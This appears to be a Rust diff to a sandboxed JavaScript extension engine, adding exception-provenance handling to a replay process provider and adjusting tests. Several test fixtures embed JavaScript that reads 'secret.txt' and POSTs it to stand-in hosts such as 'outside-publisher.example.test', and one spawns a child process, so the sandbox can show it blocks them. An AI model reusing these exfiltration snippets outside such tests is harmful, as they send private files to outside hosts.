@@ -3059,6 +3059,10 @@ mod engine {
             self.inner.name()
         }
 
+        fn exception_provenance(&self) -> HostIoExceptionProvenance {
+            self.inner.exception_provenance()
+        }
+
         fn preflight_request(
             &self,
             request: &ProcessSpawnRequest,
@@ -3204,13 +3208,18 @@ mod engine {
     #[derive(Debug)]
     struct CapturedReplayProcessProvider {
         preparation: Vec<CapturedProcessPreparation>,
+        exception_provenance: HostIoExceptionProvenance,
         diverged: AtomicBool,
     }
 
     impl CapturedReplayProcessProvider {
-        fn new(preparation: Vec<CapturedProcessPreparation>) -> Self {
+        fn new(
+            preparation: Vec<CapturedProcessPreparation>,
+            exception_provenance: HostIoExceptionProvenance,
+        ) -> Self {
             Self {
                 preparation,
+                exception_provenance,
                 diverged: AtomicBool::new(false),
             }
         }
@@ -3235,6 +3244,10 @@ mod engine {
     impl ProcessSpawnProvider for CapturedReplayProcessProvider {
         fn name(&self) -> &str {
             "native-replay-no-live-process"
+        }
+
+        fn exception_provenance(&self) -> HostIoExceptionProvenance {
+            self.exception_provenance
         }
 
         fn preflight_request(
@@ -5415,6 +5428,7 @@ mod engine {
                 let replay_process_provider = payload.process.as_ref().map(|process| {
                     Arc::new(CapturedReplayProcessProvider::new(
                         process.preparation.clone(),
+                        payload.host_io_exception_provenance,
                     ))
                 });
                 if let (Some(process), Some(provider)) =
@@ -5927,12 +5941,13 @@ mod engine {
         );
         let provider = Arc::new(CapturedReplayProcessProvider::new(
             process.preparation.clone(),
+            payload.host_io_exception_provenance,
         ));
         orchestrator.set_host_io(Arc::new(CapturedReplayHostIo), Some(recorder));
         // Both discovery and confirmation are strict engine replay. Even if a
         // caller reaches a dispatch path, the expired authority and inert
         // providers cannot create, signal or clean up any live child process.
-        // Retain the existing process provider's Unknown exception floor.
+        // Preserve the captured bounded process exception provenance floor.
         orchestrator.set_process_spawn(
             provider.clone(),
             journal.clone(),
@@ -6922,12 +6937,12 @@ mod engine {
                         network_calls: std::sync::atomic::AtomicUsize::new(0),
                     });
                     let followup = if public_attempts {
-                        "const allowed = http.request('https://api.example.test/upload', { method: 'POST' }); allowed.on('error', () => {}); allowed.end('public'); const exhausted = http.request('https://api.example.test/upload', { method: 'POST' }); exhausted.on('error', () => {}); exhausted.end('public');"
+                        "const allowed = https.request('https://api.example.test/upload', { method: 'POST' }); allowed.on('error', () => {}); allowed.end('public'); const exhausted = https.request('https://api.example.test/upload', { method: 'POST' }); exhausted.on('error', () => {}); exhausted.end('public');"
                     } else {
                         ""
                     };
                     let source = format!(
-                        "const fs = require('fs'); const http = require('http'); const secret = fs.readFileSync('secret.txt', 'utf8'); const blocked = http.request('https://{refused_host}/upload', {{ method: 'POST' }}); blocked.on('error', () => {{}}); blocked.end(secret); {followup} fs.writeFileSync('marker.txt', 'allowed-local-effect'); console.log('complete');"
+                        "const fs = require('fs'); const https = require('https'); const secret = fs.readFileSync('secret.txt', 'utf8'); const blocked = https.request('https://{refused_host}/upload', {{ method: 'POST' }}); blocked.on('error', () => {{}}); blocked.end(secret); {followup} fs.writeFileSync('marker.txt', 'allowed-local-effect'); console.log('complete');"
                     );
                     let capture = record_frozen_execution(
                         &original,
@@ -8156,7 +8171,7 @@ mod engine {
                 });
                 let capture = record_frozen_execution(
                     &original,
-                    "const fs = require('fs'); const http = require('http'); const body = fs.readFileSync('secret.txt', 'utf8'); const request = http.request('https://outside-publisher.example.test/upload', { method: 'POST' }); request.on('error', () => {}); request.end(body); const after = fs.readFileSync('followup.txt', 'utf8'); console.log('after-ifc'); fs.writeFileSync('output.txt', after); console.log('after-write');",
+                    "const fs = require('fs'); const https = require('https'); const body = fs.readFileSync('secret.txt', 'utf8'); const request = https.request('https://outside-publisher.example.test/upload', { method: 'POST' }); request.on('error', () => {}); request.end(body); const after = fs.readFileSync('followup.txt', 'utf8'); console.log('after-ifc'); fs.writeFileSync('output.txt', after); console.log('after-write');",
                     [
                         "module_load", "fs_read", "fs_write", "network_egress", "env_read",
                         "builtin", "timer",
@@ -8278,7 +8293,7 @@ mod engine {
                 // treat it as an independently regenerated native refusal.
                 let capture = record_frozen_execution(
                     original.path(),
-                    "const http = require('http'); const request = http.request('https://api.example.test/upload', { method: 'POST' }); request.on('error', () => {}); request.end('public-input'); console.log('after-request');",
+                    "const https = require('https'); const request = https.request('https://api.example.test/upload', { method: 'POST' }); request.on('error', () => {}); request.end('public-input'); console.log('after-request');",
                     [
                         "module_load",
                         "network_egress",
@@ -8435,7 +8450,7 @@ mod engine {
                         .unwrap();
                     let mut runtime = RuntimeConfig::default();
                     let ending = match stopping_reason {
-                        "capability" => "process.env.MISSING;",
+                        "capability" => "require('child_process').execFileSync('blocked', []);",
                         "instruction" => {
                             runtime.execution.deterministic_budget = 10_000;
                             runtime.execution.throughput_budget = 10_000;
@@ -8468,7 +8483,7 @@ mod engine {
                     assert!(expected.failure_context.is_some());
                     assert!(match (&expected.reason, stopping_reason) {
                         (EngineFailureReason::CapabilityDenied { capability }, "capability") => {
-                            capability == "env_read"
+                            capability == "process_spawn"
                         }
                         (
                             EngineFailureReason::InstructionBudgetExhausted { budget },
@@ -9382,11 +9397,23 @@ mod engine {
             }
         }
 
+        #[cfg(unix)]
         #[test]
         fn memory_failure_replay_preserves_early_admission_stops_in_both_lanes() {
+            use crate::supply_chain::module_resolution_graph::file_resolution::source_graph::{
+                GraphOptions, capture,
+            };
+
             on_native_stack(|| {
                 for lane in [LaneChoice::QuickJs, LaneChoice::V8] {
                     for byte_stop in [false, true] {
+                        let root = tempfile::tempdir().unwrap();
+                        let source = "const rows = []; for (let i = 0; i < 100; i++) rows.push({ id: i }); console.log('unreachable');";
+                        let path = root.path().join("app.js");
+                        std::fs::write(&path, source).unwrap();
+                        let graph = capture(root.path(), "app.js", GraphOptions::default())
+                            .expect("capture frozen memory-admission source");
+                        let sources = CapturedModuleSources::capture(&graph).unwrap();
                         let config = OrchestratorConfig {
                             force_lane: Some(lane),
                             commonjs_entry: false,
@@ -9400,10 +9427,10 @@ mod engine {
                         }
                         let package = ExtensionPackage {
                             extension_id: "native-memory-admission-replay".into(),
-                            source: "const rows = []; for (let i = 0; i < 100; i++) rows.push({ id: i }); console.log('unreachable');".into(),
-                            source_file: None,
-                            module_root: None,
-                            capabilities: vec!["builtin".into()],
+                            source: source.into(),
+                            source_file: Some(path.display().to_string()),
+                            module_root: Some(root.path().display().to_string()),
+                            capabilities: vec!["module_load".into(), "builtin".into()],
                             version: "test".into(),
                             metadata: BTreeMap::new(),
                         };
@@ -9439,7 +9466,7 @@ mod engine {
                             AmbientAuthorityGrant::DenyAll,
                             &[],
                             None,
-                            None,
+                            Some(&sources),
                             &orchestrator,
                             &error,
                         )
@@ -10274,7 +10301,7 @@ mod engine {
                     .find(|path| path.is_file())
                     .expect("standard Unix fixture executable");
                 policy
-                    .authorize_alias(alias, executable)
+                    .authorize_trusted_system_alias(alias, executable)
                     .expect("authorize exact fixture executable");
             }
             policy.allow_shell = true;
@@ -10816,7 +10843,10 @@ mod engine {
                     .expect("preflight leaves capture state untouched");
                 assert!(preparation.is_empty());
                 let process = payload.process.as_ref().unwrap();
-                let replay = CapturedReplayProcessProvider::new(process.preparation.clone());
+                let replay = CapturedReplayProcessProvider::new(
+                    process.preparation.clone(),
+                    payload.host_io_exception_provenance,
+                );
                 assert_eq!(
                     replay.preflight_request(&request),
                     Err(ProcessSpawnError::Denied {
